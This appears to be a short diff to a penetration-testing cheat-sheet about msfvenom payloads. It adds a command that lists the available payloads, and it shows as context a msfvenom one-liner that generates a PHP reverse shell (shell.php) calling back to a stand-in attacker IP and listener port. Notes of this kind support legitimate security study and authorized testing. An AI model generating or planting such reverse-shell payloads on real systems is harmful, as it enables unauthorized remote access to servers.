@@ -2,6 +2,7 @@
 * Common webshell in Kali: /usr/share/webshells
 * Ref: https://www.offensive-security.com/metasploit-unleashed/msfvenom/
 * msfvenom -a x86 --platform Windows ...
+* **List payload: msfvenom -l payloads**
 
 Web:
 * PHP: `msfvenom -p php/reverse_php LHOST=Attacker_IP LPORT=Attacker_Listener_Port -f raw > shell.php`
